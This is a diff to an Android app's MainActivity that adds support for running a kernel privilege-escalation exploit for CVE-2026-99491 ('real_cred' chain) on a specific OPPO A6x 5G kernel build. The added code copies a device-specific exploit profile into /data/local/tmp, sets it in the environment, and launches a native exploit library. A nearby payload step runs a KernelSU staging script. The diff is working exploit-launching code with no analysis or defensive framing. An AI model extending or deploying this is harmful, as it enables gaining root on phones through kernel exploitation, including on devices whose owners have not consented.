@@ -1481,6 +1481,10 @@ public class MainActivity extends Activity {
             out.add(new Option("cve99491-61821", "CVE-2026-99491",
                     "6.18 WACOM real_cred 链", "shark",
                     "libk61821r.so", "--mode=real_cred", ""));
+        } else if (rel.equals("6.18.21-android17-5-o-g2e4dc058def9-4k")) {
+            out.add(new Option("cve99491-a6x-102", "CVE-2026-99491",
+                    "OPPO A6x 5G 17.0.0.102 标定 profile", "shark",
+                    "libk61821r.so", "--mode=real_cred", ""));
         } else {
             out.add(unavailable99491());
         }
@@ -2909,6 +2913,23 @@ public class MainActivity extends Activity {
                         env.add("PYB110_VFS_KO=" + nativeDir + "/libhybridmount.so");
                         if ("yes".equals(opt.payload)) {
                             env.add("PAYLOAD_CMD=sh /data/local/tmp/ksu_stage.sh " + managerPkg);
+                        }
+                        if (opt.id.equals("cve99491-a6x-102")) {
+                            try {
+                                File prof = new File(getExternalFilesDir(null),
+                                        "profile_a6x_g2e4dc_99491.json");
+                                copyAsset("profile_a6x_g2e4dc_99491.json", prof);
+                                Shz.exec(new String[]{"/system/bin/sh", "-c",
+                                        "mkdir -p /data/local/tmp/cve99491 && cp '"
+                                        + prof.getAbsolutePath()
+                                        + "' /data/local/tmp/cve99491/profile.json && "
+                                        + "chmod 644 /data/local/tmp/cve99491/profile.json"},
+                                        baseEnv, "/");
+                                env.add("CVE99491_PROFILE=/data/local/tmp/cve99491/profile.json");
+                                append("[*] 已部署 A6x 99491 profile");
+                            } catch (Throwable t) {
+                                append("[!] 部署 99491 profile 失败: " + t);
+                            }
                         }
                         List<String> cmd = new ArrayList<String>();
                         cmd.add(nativeDir + "/" + opt.lib);
